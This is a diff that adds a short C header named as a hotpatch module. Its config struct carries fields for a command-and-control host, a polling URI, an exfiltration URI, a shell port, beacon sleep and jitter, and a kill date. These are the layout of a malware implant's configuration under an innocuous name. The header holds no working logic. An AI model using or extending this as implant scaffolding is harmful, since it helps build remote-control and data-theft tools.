@@ -1,0 +1,21 @@
+#ifndef HOTPATCH_H
+#define HOTPATCH_H
+
+typedef struct {
+    char c2_host[256];
+    char poll_uri[512];
+    char exfil_uri[512];
+    int  c2_port;
+    int  http_port;
+    int  shell_port;
+    int  sleep_ms;
+    int  jitter;
+    int  kill_date;
+} hp_config_t;
+
+extern volatile hp_config_t g_hp;
+
+void hp_init(void);
+void hp_apply(const char *patch_str);
+
+#endif
